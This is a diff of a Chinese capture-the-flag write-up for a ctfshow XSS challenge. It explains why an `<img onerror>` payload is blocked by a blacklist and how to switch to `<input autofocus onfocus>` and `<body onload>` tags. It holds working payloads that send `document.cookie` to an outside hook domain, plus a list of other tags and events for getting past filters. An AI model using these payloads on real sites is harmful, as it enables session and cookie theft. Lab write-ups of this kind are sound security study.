@@ -5467,19 +5467,23 @@ http://127.0.0.1 / target.php ? key=ctfshow_bot_key
 
 ![alt text](image-111.png)
 
-这题和 317 一个思路：`<script>` 还是被过滤，`<img>` 我先写的是
+这题和 317 一个思路：`<script>` 被过滤，`<img>` 也不让用。我最先试的就是最基础那句
 
 ```
-<img scr=x onerror="this.src='//firefly.xiyue-chao.com/hook-x7k2?c='+document.cookie">
+<img src=x onerror=alert(1)>
 ```
 
-打不通。后来一看是 `scr` 拼错了，正确的是 `src` —— 浏览器把 `scr` 当成不认识的属性直接丢掉，图片请求根本没发出去，自然也不会有 `onerror`。换成下面这两个，cookie 和 flag 都回来了。
+提交上去页面一点动静都没有，连弹窗都不弹，说明黑名单里明确有 `img`（大概率把 `onerror` 一起拦了）。这是**被过滤**，不是外带地址写错——真要是地址的问题，`alert(1)` 也该弹。
+
+但下面这两句都能过，cookie 和 flag 都回来了：
 
 ```
 <input autofocus onfocus="new Image().src='//firefly.xiyue-chao.com/hook-x7k2?c='+document.cookie">
 
 <body onload="new Image().src='//firefly.xiyue-chao.com/hook-x7k2?c='+document.cookie">
 ```
+
+关键是它们**一个 img 标签都不带**：`new Image()` 是 JS 里的构造器，字母是 `Image`，而黑名单匹配的是 `img` 这个标签名，一个字母都对不上；`onfocus`、`onload` 也不在名单里。
 
 #### 1.`<input autofocus onfocus>` 为什么能成
 
@@ -5504,13 +5508,13 @@ http://127.0.0.1 / target.php ? key=ctfshow_bot_key
 
 一个"早"，一个"晚但稳"，都能赶在 bot 关页面之前跑完。
 
-#### 4.`<img>` 打不通按这个顺序查
+#### 4.`<img>` 被拦之后怎么换
 
-1. **拼写**：`scr` 不是 `src`，这次就栽在这；
-2. **JS 写进了属性值**：`<img src="//hook?c="+document.cookie>` 里的拼接是纯文本，HTML 不会去算它；
-3. **img / onerror 被黑名单**：回头看返回的 HTML 里这两个还在不在；
-4. **外域超时**：`src` 指外面，DNS 慢，图还没"失败"bot 就关了，换成 `src=1` 再打一次就能区分。
+1. **先用 `alert(1)` 确认**：`<img src=x onerror=alert(1)>` 不弹，就说明是过滤，别再折腾外带地址；
+2. **看返回的 HTML**：`img` 标签被整个删掉，还是标签在、`onerror` 被删，决定你是要换标签还是换事件；
+3. **换标签**：`svg`、`input`、`details` 这些不带 img 的；
+4. **换事件**：`onfocus`（配 autofocus）、`ontoggle`、`onanimationstart`，触发条件一样是零交互。
 
 #### 5.简记
 
-<font color="red">`onfocus` 是"解析到就跑"，`onload` 是"属性合并、等加载完"，两个都不靠用户点；`<img>` 得先保证 `src` 拼对、请求真发出去了，`onerror` 才有机会。</font>
+<font color="red">`<img>` 是被黑名单直接拦死的，别再怀疑地址；绕法是换掉"标签和事件名"——`new Image()` 不含 `img`，`onfocus` 不在名单里，`<input autofocus>` 解析到就跑，`<body onload>` 靠属性合并等 load 触发，两个都不靠用户点。</font>
